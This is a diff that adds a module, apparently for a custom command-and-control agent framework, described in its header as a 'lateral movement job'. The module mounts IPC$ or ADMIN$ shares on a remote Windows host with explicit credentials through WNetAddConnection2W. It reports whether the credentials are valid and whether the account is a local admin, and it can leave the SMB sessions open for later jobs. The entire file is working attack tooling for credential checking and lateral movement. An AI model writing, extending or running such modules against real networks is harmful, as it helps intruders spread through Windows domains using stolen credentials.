@@ -1,0 +1,236 @@
+# smb_mount.cube - lateral movement job: mount \\host\IPC$ (option ADMIN$) with
+# explicit credentials via WNetAddConnection2W, report success/error with the
+# Win32 error code + GetLastError captured via FFI_LAST_ERR, then optionally
+# tear the connection(s) down with WNetCancelConnection2W.
+#
+# Usage (agent job args):
+#   smb_mount.bc <host> <user DOMAIN\x> <pass> [share] [cleanup]
+#     share   : IPC$ (default) | ADMIN$ | BOTH        -> which shares to mount
+#     cleanup : yes (default) | no                     -> WNetCancelConnection2W at end
+#
+# Example:
+#   runbc modules/smb_mount.bc 10.5.10.11 CORP\jdoe 'Passw0rd!' ADMIN$ yes
+#
+# Win32 note: WNetAddConnection2W(lpNetResource, lpPassword, lpUserName, dwFlags)
+# the password comes BEFORE the user name. dwFlags=0 keeps the connection
+# session-scoped (no profile update). Re-using creds already bound to the
+# target from the same logon session yields error 1219
+# (ERROR_SESSION_CREDENTIAL_CONFLICT).
+#
+# Compile (job namespace: proc 3000+, helpers 6000+, globals 0+):
+#   python3 tools/cube_lang.py modules/smb_mount.cube -o modules/smb_mount.bc \
+#       --pid-base 3000 --helper-base 6000
+#
+# META name: smb_mount
+# META desc: mount (optionally both) \host shares with explicit creds and report Win32 errors
+# META platform: windows
+# META pack: lat
+# META arg: host "target host to mount shares on" required
+# META arg: user "DOMAIN\\user to authenticate as, '-' = current token context" required
+# META arg: pass "account password, '-' with user='-'" required secret
+# META arg: share "which shares to mount" default=IPC$ choices=IPC$,ADMIN$,BOTH
+# META arg: cleanup "tear the connection(s) down at the end" default=yes choices=yes,no
+
+#import types
+
+lib("mpr.dll")
+extern("DWORD WNetAddConnection2W(NETRESOURCEW* lpNetResource, LPCWSTR lpPassword, LPCWSTR lpUserName, DWORD dwFlags)")
+extern("DWORD WNetCancelConnection2W(LPCWSTR lpName, DWORD dwFlags, BOOL fForce)")
+extern("DWORD WNetGetLastErrorW(LPDWORD lpError, LPWSTR lpErrorBuf, DWORD nErrorBufSize, LPWSTR lpNameBuf, DWORD nNameBufSize)")
+lib("kernel32.dll")
+extern("DWORD GetLastError()")
+
+struct("""
+NETRESOURCEW le pack=8:
+  dwScope u32
+  dwType u32
+  dwDisplayType u32
+  dwUsage u32
+  lpLocalName ptr
+  lpRemoteName ptr
+  lpComment ptr
+  lpProvider ptr
+""")
+
+# RESOURCETYPE_ANY = 0 (IPC$), RESOURCETYPE_DISK = 1 (ADMIN$)
+
+def smb_err_text(code):
+    # human-readable text for the common WNet error codes
+    if code == 0:
+        return "NO_ERROR"
+    if code == 5:
+        return "ERROR_ACCESS_DENIED (insufficient rights / share access denied)"
+    if code == 51:
+        return "ERROR_UNEXP_NET_ERR"
+    if code == 53:
+        return "ERROR_BAD_NETPATH (host not found / no SMB path)"
+    if code == 66:
+        return "ERROR_BAD_DEV_TYPE (invalid resource type)"
+    if code == 86:
+        return "ERROR_INVALID_PASSWORD"
+    if code == 1203:
+        return "ERROR_NO_NET_OR_BAD_PATH (no network route to the host)"
+    if code == 1208:
+        return "ERROR_EXTENDED_ERROR (see WNetGetLastError)"
+    if code == 1219:
+        return "ERROR_SESSION_CREDENTIAL_CONFLICT (other creds already bound to this host: cleanup or previous logoff)"
+    if code == 1222:
+        return "ERROR_NO_NETWORK"
+    if code == 1231:
+        return "ERROR_NETWORK_UNREACHABLE"
+    if code == 1326:
+        return "ERROR_LOGON_FAILURE (invalid user or password)"
+    if code == 1331:
+        return "ERROR_ACCOUNT_DISABLED"
+    if code == 1385:
+        return "ERROR_LOGON_TYPE_NOT_GRANTED ('Access this computer from the network' right denied)"
+    return "see Win32 doc (system error code)"
+
+
+def smb_extended_error():
+    # extended message from the network provider (WNetGetLastErrorW) - useful
+    # for 1208 ERROR_EXTENDED_ERROR style failures; silent when no extension
+    smb_ge_ec = mem.new(4)
+    mem.set_le(smb_ge_ec, 0, 4, 0)
+    smb_ge_eb = mem.new(2048)
+    smb_ge_nb = mem.new(512)
+    smb_ge_rc = WNetGetLastErrorW(mem.ptr(smb_ge_ec), mem.ptr(smb_ge_eb), 1024, mem.ptr(smb_ge_nb), 256)
+    if istype(smb_ge_rc, types.INT):
+        if smb_ge_rc == 0:
+            smb_ge_code = mem.get_le(smb_ge_ec, 0, 4)
+            if smb_ge_code != 0:
+                smb_ge_msg = enc.utf16lez_to_str(mem.read(smb_ge_eb, 0, 2048))
+                print("[smb_mount] WNetGetLastErrorW: code=", smb_ge_code, " msg=", smb_ge_msg)
+    return 0
+
+
+def smb_unmount_share(mnt_unershare):
+    # WNetCancelConnection2W(<\\host\share>, 0, force=1); returns the WNet error code
+    smb_c_err = WNetCancelConnection2W(mnt_unershare, 0, 1)
+    if istype(smb_c_err, types.INT):
+        if smb_c_err != 0:
+            print("[smb_mount] cleanup ", mnt_unershare, " err=", smb_c_err, " (", smb_err_text(smb_c_err), ")")
+        return smb_c_err
+    print("[smb_mount] WNetCancelConnection2W: FFI fault, ffi_last_err=", ffi.last_err())
+    return 6
+
+
+def smb_mount_one(mnt_host, mnt_share, mnt_user, mnt_passwd):
+    # builds \\<host>\<share>, fills a NETRESOURCEW, calls WNetAddConnection2W.
+    # returns the WNet error code (0 = mounted), 6 = FFI fault, 99 bad arg.
+    if mnt_host == "":
+        print("[smb_mount] empty host")
+        return 99
+    smb_remote = "\\\\" + mnt_host + "\\" + mnt_share
+
+    smb_nr = NETRESOURCEW.new()
+    NETRESOURCEW.dwScope(smb_nr, 0)                  # 0 = CONNECT (default)
+    if mnt_share == "IPC$":
+        NETRESOURCEW.dwType(smb_nr, 0)              # RESOURCETYPE_ANY
+    else:
+        NETRESOURCEW.dwType(smb_nr, 1)              # RESOURCETYPE_DISK (ADMIN$)
+    NETRESOURCEW.dwDisplayType(smb_nr, 0)
+    NETRESOURCEW.dwUsage(smb_nr, 0)
+    NETRESOURCEW.lpLocalName(smb_nr, 0)             # NULL: device-less connection
+    NETRESOURCEW.lpComment(smb_nr, 0)
+    NETRESOURCEW.lpProvider(smb_nr, 0)              # NULL: any provider
+    smb_rb = enc.utf16lez(smb_remote)
+    smb_rm = mem.new(bytes.len(smb_rb))
+    mem.write(smb_rm, 0, smb_rb)
+    NETRESOURCEW.lpRemoteName(smb_nr, mem.ptr(smb_rm))
+
+    mnt_u_in = mnt_user
+    mnt_p_in = mnt_passwd
+    if mnt_user == "-":
+        mnt_u_in = 0          # NULL creds = current token context (kerberos/SSPI)
+    if mnt_passwd == "-":
+        mnt_p_in = 0
+    print("[smb_mount] WNetAddConnection2W ", smb_remote, " user=", mnt_user, " ...")
+    smb_err = WNetAddConnection2W(mem.ptr(smb_nr), mnt_p_in, mnt_u_in, 0)
+    if istype(smb_err, types.INT):
+        if smb_err == 0:
+            print("[smb_mount] OK: ", smb_remote, " mounted (SMB session established)")
+            if mnt_user != "":
+                print("[smb_mount]   -> creds ", mnt_user, " valid on ", mnt_host)
+        else:
+            print("[smb_mount] FAIL ", smb_remote, " err=", smb_err, " GetLastError(FFI_LAST_ERR)=", ffi.last_err())
+            print("[smb_mount]   UNC sent: ", smb_remote)
+            smb_extended_error()
+            print("[smb_mount]   ", smb_err_text(smb_err))
+        return smb_err
+    print("[smb_mount] FFI fault (call not made), ffi_last_err=", ffi.last_err())
+    return 6
+
+
+def main():
+    config.set("POLY", "FFI", 1)
+
+    if args.count() < 3:
+        print("usage: smb_mount <host> <user DOMAIN\\x> <pass> [IPC$|ADMIN$|BOTH] [cleanup=yes|no]")
+        return 1
+
+    m_host = args.get(0)
+    m_user = args.get(1)
+    m_passwd = args.get(2)
+    m_share = "IPC$"
+    if args.count() >= 4:
+        m_share = args.get(3)
+    m_cleanup = "yes"
+    if args.count() >= 5:
+        m_cleanup = args.get(4)
+
+    if m_share == "IPC$":
+        m_do_ipc = 1
+        m_do_admin = 0
+    else:
+        if m_share == "ADMIN$":
+            m_do_ipc = 1
+            m_do_admin = 1
+        else:
+            if m_share == "BOTH":
+                m_do_ipc = 1
+                m_do_admin = 1
+            else:
+                print("[smb_mount] unknown share: ", m_share, " (IPC$|ADMIN$|BOTH)")
+                return 1
+
+    m_status = 0
+
+    # mount IPC$ first (SMB session + creds validation), then ADMIN$ if requested.
+    print("=== smb_mount: target ", m_host, " user=", m_user, " shares=", m_share, " ===")
+    m_r = calltry(smb_mount_one, m_host, "IPC$", m_user, m_passwd)
+    if istype(m_r, types.INT):
+        if m_r != 0:
+            m_status = 1
+    else:
+        print("[smb_mount] VM error (IPC$): ", geterr(), " ", sys.errstr(geterr()))
+        return 1
+    if m_do_admin == 1:
+        m_r2 = calltry(smb_mount_one, m_host, "ADMIN$", m_user, m_passwd)
+        if istype(m_r2, types.INT):
+            if m_r2 != 0:
+                m_status = 1
+            else:
+                print("[smb_mount] reminder: ADMIN$ == C:\\Windows\\ on the target")
+                print("[smb_mount] mounting ADMIN$ proves the target account is a local admin")
+        else:
+            print("[smb_mount] VM error (ADMIN$): ", geterr(), " ", sys.errstr(geterr()))
+            return 1
+
+    if m_status != 0:
+        print("=== smb_mount: FAILED (see codes above) ===")
+    else:
+        print("=== smb_mount: SUCCESS ===")
+
+    # cleanup (parameter, default yes)
+    if m_cleanup == "yes":
+        print("[smb_mount] cleanup: WNetCancelConnection2W (force)")
+        smb_unmount_share("\\\\" + m_host + "\\IPC$")
+        if m_do_admin == 1:
+            smb_unmount_share("\\\\" + m_host + "\\ADMIN$")
+    else:
+        print("[smb_mount] cleanup requested: no - connections left open (SMB session reusable by the next jobs)")
+
+    return m_status
+
+main()
